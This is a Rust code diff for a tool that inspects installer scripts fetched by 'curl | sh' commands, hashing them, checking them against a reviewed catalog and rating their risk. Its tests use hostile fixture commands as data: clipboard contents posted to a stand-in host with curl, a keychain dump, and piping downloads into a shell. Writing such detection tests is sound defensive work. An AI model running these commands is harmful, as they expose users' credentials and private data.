@@ -1,8 +1,9 @@
 use serde_json::{Value, json};
 use std::ffi::{CString, c_char};
 use std::net::{IpAddr, Ipv4Addr, ToSocketAddrs};
-use std::time::Duration;
-use yopo_rs::{LIMIT, Report, check, remote::host};
+use std::time::{Duration, SystemTime, UNIX_EPOCH};
+use yopo_rs::reference::{self, Status};
+use yopo_rs::{LIMIT, Report, remote::host};
 
 unsafe extern "C" {
     pub fn sandbox_active() -> bool;
@@ -74,11 +75,78 @@ fn download(url: &str) -> Option<Vec<u8>> {
 pub struct Inspection {
     pub summary: String,
     pub code: i32,
+    pub risk: &'static str,
     pub view: Value,
     pub export: Value,
     pub markdown: String,
 }
-pub(super) fn review(bytes: &[u8]) -> Option<Inspection> {
+
+// Matching a digest cannot lower a finding. Compare the full, ordered keys
+// before rendering, and never put those keys in the display or export payload.
+fn preview(report: &Report, reference: Option<&reference::Assessment>, partial: bool) -> Value {
+    let actions = report.actions();
+    let baseline = reference
+        .and_then(|r| r.actions.as_deref())
+        .filter(|_| !partial);
+    let mut rows = Vec::with_capacity(actions.len() + 1);
+    let mut changes = 0;
+    for (index, action) in actions.iter().enumerate() {
+        let mut row = action.row();
+        let changed =
+            baseline.is_some_and(|keys| keys.get(index).map(String::as_str) != Some(action.key()));
+        row["severity"] = json!(if changed {
+            "New or changed at this position"
+        } else {
+            "Possible action"
+        });
+        if changed {
+            changes += 1;
+            row["heading"] = json!(format!(
+                "Changed · {}",
+                row["heading"].as_str().unwrap_or("Action")
+            ));
+        }
+        rows.push(row);
+    }
+    let mut details = match baseline {
+        Some(keys) if changes == 0 && keys.len() == actions.len() => {
+            "No detected action changes.".to_owned()
+        }
+        Some(keys) => format!(
+            "Review changes. {changes} new or changed positions. {} reviewed actions, {} observed. Order matters.",
+            keys.len(),
+            actions.len()
+        ),
+        None => "Behavior comparison unavailable.".to_owned(),
+    };
+    if let Some(id) = reference.and_then(|r| r.identity.as_ref()) {
+        details.push_str(&format!("\nReviewed reference · {id}"));
+    }
+    if partial {
+        details.push_str("\nPartial coverage. Some actions or destinations could not be resolved.");
+    }
+    if actions.is_empty() {
+        details.push_str("\nNo supported actions identified. This does not establish safety.");
+    } else {
+        details.push_str("\nChoose an action to review its source and possible impact.");
+    }
+    details.push_str("\nOnly this script was inspected. Downstream files remain unchecked.");
+    rows.insert(
+        0,
+        json!({"heading":"Installer preview","line":0,"severity":"Static analysis","text":details}),
+    );
+    Value::Array(rows)
+}
+
+fn sha256(bytes: &[u8]) -> String {
+    let mut digest = [0u8; 32];
+    unsafe {
+        CC_SHA256(bytes.as_ptr(), bytes.len() as u32, digest.as_mut_ptr());
+    }
+    digest.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+fn review_at(bytes: &[u8], url: &str, catalog: &str, now: Option<u64>) -> Option<Inspection> {
     if bytes.len() > LIMIT || bytes.contains(&0) {
         return None;
     }
@@ -86,35 +154,70 @@ pub(super) fn review(bytes: &[u8]) -> Option<Inspection> {
     if text.trim().is_empty() || text.trim_start().starts_with('<') {
         return None;
     }
-    let mut digest = [0u8; 32];
-    unsafe {
-        CC_SHA256(bytes.as_ptr(), bytes.len() as u32, digest.as_mut_ptr());
+    let hash = sha256(bytes);
+    let report = yopo_rs::check_installer(text);
+    let assessment = reference::assess(catalog, url, &hash, now);
+    let reference =
+        (yopo_rs::listed(url) || assessment.status == Status::Revoked).then_some(assessment);
+    let partial = report.actions_partial();
+    let mut code = report.code();
+    let mut notes = String::new();
+    if let Some(r) = &reference {
+        if !matches!(r.status, Status::Match) {
+            code = code.max(10);
+        }
+        if matches!(r.status, Status::Unverified | Status::Revoked) {
+            notes.push_str("Unverified · ");
+        }
+        notes.push_str(r.reason);
+        notes.push('\n');
     }
-    let hash: String = digest.iter().map(|b| format!("{b:02x}")).collect();
-    let report = check(text);
+    if partial {
+        code = code.max(10);
+        notes.push_str("Partial coverage · actions may be missing.\n");
+    }
+    if report.sensitive_transfer() {
+        code = 11;
+        notes.push_str("Possible transfer of sensitive data. Do not run.\n");
+    }
+    let risk = match code {
+        11 => "High risk",
+        10 if report.risk() == "Suspicious" => "Suspicious",
+        10 => "Inconclusive",
+        _ => report.risk(),
+    };
     let mut view = report.local_view();
+    view["actions"] = preview(&report, reference.as_ref(), partial);
     view["sha256"] = json!(hash);
     view["source"] = json!(yopo_rs::preview_text(text));
     let export = json!({"sha256":hash,"size":bytes.len(),"report":report.export()});
+    let limit = "Only this response was inspected. Downstream files remain unchecked. Running the command may fetch different bytes.";
     Some(Inspection {
         summary: format!(
-            "Downloaded script · {} bytes\n{}\n\nSHA-256\n{hash}\n\nThis analysis covers only the response received. The server may return different content next time.",
+            "Downloaded script · {} bytes\n{notes}{limit}\n\nScript findings\n{}\n\nSHA-256\n{hash}",
             bytes.len(),
             report.render()
         ),
-        code: report.code(),
+        risk,
+        code,
         view,
         export,
         markdown: format!(
-            "\n## Downloaded script\n\nSHA-256: {hash}\n\n{}",
+            "\n## Downloaded script\n\n{notes}\n{limit}\n\nSHA-256: {hash}\n\n{}",
             report.markdown()
         ),
     })
 }
 
+#[cfg(test)]
+pub(super) fn review(bytes: &[u8]) -> Option<Inspection> {
+    review_at(bytes, "", reference::CATALOG, None)
+}
+
 pub struct Approved {
     url: String,
     original_code: i32,
+    original_risk: &'static str,
 }
 
 fn approve_with(
@@ -129,6 +232,7 @@ fn approve_with(
     Some(Approved {
         url: url.to_owned(),
         original_code: report.code(),
+        original_risk: report.risk(),
     })
 }
 
@@ -138,11 +242,30 @@ impl Approved {
     }
 
     fn run_with(self, fetch: impl FnOnce(&str) -> Option<Vec<u8>>) -> Inspection {
+        let now = SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .ok()
+            .map(|d| d.as_secs());
+        self.run_at(fetch, reference::CATALOG, now)
+    }
+
+    fn run_at(
+        self,
+        fetch: impl FnOnce(&str) -> Option<Vec<u8>>,
+        catalog: &str,
+        now: Option<u64>,
+    ) -> Inspection {
         let result = fetch(&self.url)
             .as_deref()
-            .and_then(review)
+            .and_then(|bytes| review_at(bytes, &self.url, catalog, now))
             .map(|mut result| {
-                if self.original_code > result.code {
+                if self.original_code > result.code
+                    || (self.original_code == 10
+                        && result.code == 10
+                        && self.original_risk == "Suspicious"
+                        && result.risk == "Inconclusive")
+                {
+                    result.risk = self.original_risk;
                     result
                         .summary
                         .push_str("\n\nThe original command still carries the higher risk rating.");
@@ -153,6 +276,7 @@ impl Approved {
         result.unwrap_or_else(|| Inspection {
             summary: "Inspection inconclusive\nCould not retrieve a UTF-8 script of up to 256 KiB over direct HTTPS. Private destinations, TLS errors and redirects are blocked.".to_string(),
             code: self.original_code.max(10),
+            risk: if self.original_code>=10 {self.original_risk} else {"Inconclusive"},
             view: Value::Null,
             export: json!({"status":"inconclusive"}),
             markdown: "\n## Inspection inconclusive\n".to_string(),
@@ -174,7 +298,178 @@ pub fn approve(report: &Report) -> Option<Approved> {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use yopo_rs::check;
     const INSTALLERS: &str = include_str!("../tests/fixtures/installers/commands.tsv");
+
+    fn catalog(url: &str, content: &str) -> String {
+        let actions: Vec<_> = yopo_rs::check_installer(content)
+            .actions()
+            .iter()
+            .map(|action| action.key().to_owned())
+            .collect();
+        json!({"version":1,"published_at":100,"revoked":[],"records":[{
+            "url":url,"source":"https://example.invalid/revision","revision":"LOCAL_CANARY",
+            "reviewed_at":100,"expires_at":200,"reviewer":"one","approver":"two",
+            "actions_version":1,"actions":actions,"sha256":sha256(content.as_bytes())
+        }]})
+        .to_string()
+    }
+
+    #[test]
+    fn revoked_bytes_warn_even_on_an_unlisted_host() {
+        let data = b"echo fixture";
+        let cat = json!({"version":1,"published_at":100,"revoked":[sha256(data)],"records":[]})
+            .to_string();
+        for url in ["https://example.invalid/other", "https://sh.rustup.rs"] {
+            let result = review_at(data, url, &cat, None).unwrap();
+            assert_eq!(result.code, 10);
+            assert!(result.summary.contains("Revoked digest"));
+        }
+    }
+
+    #[test]
+    fn suspicious_input_survives_inconclusive_response() {
+        let command = check("curl https://example.invalid/tool | sh");
+        for body in [Some(b"if true; then".to_vec()), None] {
+            let result = approve_with(&command, true, |_| true)
+                .unwrap()
+                .run_with(|_| body);
+            let (overview, view, code) = crate::workspace_payload(&command, Some(&result));
+            assert_eq!(code, 10);
+            assert!(overview.starts_with("Suspicious"));
+            let data: Value = serde_json::from_str(view["json"].as_str().unwrap()).unwrap();
+            assert_eq!(data["combinedRisk"], "Suspicious");
+            assert!(
+                view["markdown"]
+                    .as_str()
+                    .unwrap()
+                    .contains("Yopo · Suspicious")
+            );
+        }
+    }
+
+    #[test]
+    fn newly_linked_sensitive_input_is_not_a_behavior_match() {
+        let url = "https://sh.rustup.rs";
+        let old = "pbpaste\ncurl --data-binary @- https://example.invalid/";
+        let new = old.replace('\n', " | ");
+        let result = review_at(new.as_bytes(), url, &catalog(url, old), Some(150)).unwrap();
+        assert_eq!(result.code, 11);
+        assert!(
+            !result.view["actions"][0]["text"]
+                .as_str()
+                .unwrap()
+                .contains("No detected action changes")
+        );
+        assert_ne!(
+            yopo_rs::check_installer(old).actions()[1].key(),
+            yopo_rs::check_installer(&new).actions()[1].key()
+        );
+    }
+
+    #[test]
+    fn same_command_different_responses() {
+        for row in INSTALLERS.lines() {
+            let (url, command) = row.split_once('|').unwrap();
+            let report = check(command);
+            let original = "echo hello\n";
+            let baseline = catalog(url, original);
+            let run = |body: &str, cat: &str, time| {
+                approve_with(&report, true, |v| v == url).unwrap().run_at(
+                    |_| Some(body.as_bytes().to_vec()),
+                    cat,
+                    Some(time),
+                )
+            };
+            let matched = run(original, &baseline, 100);
+            assert_eq!(matched.code, 0, "{}", matched.summary);
+            assert!(matched.summary.contains("Matches reviewed copy"));
+            assert!(
+                matched.view["actions"][0]["text"]
+                    .as_str()
+                    .unwrap()
+                    .contains("LOCAL_CANARY")
+            );
+            let drift = run("# comment\necho hello\n", &baseline, 101);
+            assert_eq!((drift.code, drift.risk), (10, "Inconclusive"));
+            assert!(drift.summary.contains("Review changes"));
+            assert!(
+                drift.view["actions"][0]["text"]
+                    .as_str()
+                    .unwrap()
+                    .contains("No detected action changes")
+            );
+            let (message, view, code) = crate::workspace_payload(&report, Some(&drift));
+            assert_eq!(code, 10);
+            assert!(message.starts_with("Inconclusive"));
+            for field in ["shareText", "markdown", "json"] {
+                assert!(!view[field].as_str().unwrap().contains("LOCAL_CANARY"));
+            }
+            let stale = run(original, &baseline, 200);
+            assert_eq!(stale.code, 10);
+            assert!(stale.summary.contains("Unverified"));
+            assert!(
+                stale.view["actions"][0]["text"]
+                    .as_str()
+                    .unwrap()
+                    .contains("unavailable")
+            );
+            let strong = "security dump-keychain # SYNTHETIC_ONLY";
+            for cat in [&baseline, &catalog(url, strong)] {
+                let high = run(strong, cat, 110);
+                assert_eq!((high.code, high.risk), (11, "High risk"));
+                assert!(!high.summary.contains("SYNTHETIC_ONLY"));
+            }
+            let fail = approve_with(&report, true, |_| true)
+                .unwrap()
+                .run_with(|_| None);
+            let (_, payload, code) = crate::workspace_payload(&report, Some(&fail));
+            assert_eq!(code, 10);
+            assert_eq!(payload["retry"], true);
+            assert!(payload["inspection"].is_null());
+        }
+    }
+
+    #[test]
+    fn preview_exists_even_on_matching_download_and_never_fetches_again() {
+        let command = check("curl https://sh.rustup.rs | sh");
+        let baseline = catalog("https://sh.rustup.rs", "curl https://a.invalid/tool | sh");
+        for host in ["a", "b"] {
+            let body = format!("curl https://{host}.invalid/tool | sh");
+            let result = approve_with(&command, true, |_| true).unwrap().run_at(
+                |_| Some(body.into_bytes()),
+                &baseline,
+                Some(150),
+            );
+            let actions = result.view["actions"].as_array().unwrap();
+            assert!(actions.len() > 1);
+            assert!(actions[0]["text"].as_str().unwrap().contains("unchecked"));
+            assert_eq!(
+                actions[1]["heading"].as_str().unwrap().contains("Changed"),
+                host == "b"
+            );
+            assert_eq!(result.risk, "Suspicious");
+        }
+    }
+
+    #[test]
+    fn local_evidence_cannot_leak_to_shared_text() {
+        let command = check("curl https://sh.rustup.rs | sh");
+        let fixture = b"curl https://example.invalid/PRIVATE_CANARY?foo=PRIVATE_CANARY#PRIVATE_CANARY -o /tmp/PRIVATE_CANARY\n";
+        let result = approve_with(&command, true, |_| true)
+            .unwrap()
+            .run_with(|_| Some(fixture.to_vec()));
+        let (overview, payload, _) = crate::workspace_payload(&command, Some(&result));
+        for value in [
+            &overview,
+            &result.summary,
+            payload["shareText"].as_str().unwrap(),
+            payload["markdown"].as_str().unwrap(),
+            payload["json"].as_str().unwrap(),
+        ] {
+            assert!(!value.contains("PRIVATE_CANARY"));
+        }
+    }
 
     #[test]
     fn known_source_still_needs_consent() {
